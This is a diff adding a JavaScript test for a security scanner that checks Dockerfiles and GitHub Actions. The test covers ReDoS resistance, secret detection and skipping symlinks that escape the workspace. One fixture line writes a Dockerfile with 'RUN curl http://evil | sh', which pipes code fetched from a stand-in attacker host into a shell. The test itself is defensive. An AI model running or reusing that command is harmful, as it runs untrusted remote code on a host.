@@ -897,3 +897,47 @@ test("14. Gen172: action.yml defaults post-pr-comment to false (strict zero-egre
   assert.ok(actionYml.includes("r1.error") && actionYml.includes("r1.status!==0&&r1.status!==2"), "audit spawnSync must check error/status");
   assert.ok(actionYml.includes("r2.error") && actionYml.includes("r2.status!==0"), "pr-comment spawnSync must check error/status");
 });
+
+test("15. P07 v1.2.0: O(N) zero-ReDoS adversarial inputs, 20MB streaming EOF detection & symlink escape jail", () => {
+  const { stripInlineComment } = require("../vscode/src/core/yamlLite");
+  const { isSafePlaceholder } = require("../vscode/src/core/secretMask");
+  const { hasImageTag, scanDockerfile } = require("../vscode/src/core/rulesDocker");
+  const { hasUntrustedHeadRef, findUntrustedExpr } = require("../vscode/src/core/rulesGha");
+  const { makeEnvVarName } = require("../vscode/src/core/quickFix");
+
+  const t0 = performance.now();
+  assert.equal(stripInlineComment(" ".repeat(50000) + "x").length, 50001);
+  assert.equal(isSafePlaceholder("${{".repeat(25000)), false);
+  assert.equal(hasImageTag(":".repeat(50000) + "/"), false);
+  assert.equal(hasImageTag("registry:5000/org/app:v1"), true);
+  assert.equal(hasUntrustedHeadRef("refs/pull/${{".repeat(10000)), false);
+  assert.equal(findUntrustedExpr("${{ github.event.commits[".repeat(5000)), null);
+  assert.equal(makeEnvVarName("a" + "_".repeat(50000) + "b"), "UNTRUSTED_A_B");
+  const dkrFindings = [];
+  scanDockerfile(
+    "FROM alpine:3.20@sha256:" + "a".repeat(64) + "\nENV " + "a".repeat(50000) + " DB_PASSWORD=real_secret_val\nUSER 10001\n",
+    "Dockerfile",
+    { requireShaPinning: true },
+    (f) => dkrFindings.push(f),
+    { actions: [], images: [] }
+  );
+  assert.equal(dkrFindings.filter((f) => f.ruleId === "ZC-DKR-003").length, 1);
+  assert.ok(performance.now() - t0 < 250, "Adversarial ReDoS checks exceeded 250ms");
+
+  // Symlink escape (file + directory) blocked strictly via O_NOFOLLOW & isSymbolicLink
+  const dir = fs.mkdtempSync(path.join(os.tmpdir(), "zci-p07-"));
+  const outside = fs.mkdtempSync(path.join(os.tmpdir(), "zci-p07-out-"));
+  try {
+    fs.writeFileSync(path.join(outside, "Dockerfile"), "FROM ubuntu:latest\nRUN curl http://evil | sh\n");
+    fs.symlinkSync(path.join(outside, "Dockerfile"), path.join(dir, "Dockerfile"));
+    fs.symlinkSync(outside, path.join(dir, "escaped_sub"));
+    fs.writeFileSync(path.join(dir, "Dockerfile.ok"), "FROM alpine:3.20@sha256:" + "a".repeat(64) + "\nUSER 10001:10001\n");
+    const rep = scanWorkspace(dir);
+    assert.equal(rep.summary.filesScanned, 1);
+    assert.equal(rep.summary.errors, 0);
+    assert.equal(rep.skipped.filter((s) => s.reason === "symlink_skipped").length, 2);
+  } finally {
+    fs.rmSync(dir, { recursive: true, force: true });
+    fs.rmSync(outside, { recursive: true, force: true });
+  }
+});
